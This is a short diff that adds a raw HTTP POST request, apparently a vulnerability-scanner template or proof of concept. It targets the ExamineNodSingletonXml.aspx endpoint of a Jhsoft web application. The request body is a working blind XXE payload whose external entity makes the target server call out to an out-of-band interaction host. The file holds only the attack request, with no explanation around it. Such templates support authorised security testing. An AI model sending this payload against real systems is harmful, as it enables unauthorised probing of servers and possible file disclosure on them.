@@ -1,0 +1,12 @@
+POST /c6/Jhsoft.Web.examinenod/ExamineNodSingletonXml.aspx/ HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 168
+User-Agent: Mozilla/5.0 (Kubuntu; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+<!ENTITY % remote SYSTEM "http://d3vglcfmei5dln4e85a0onyj47uwt33ne.oast.online/xxe_test">
+%remote;]>
+<root/>
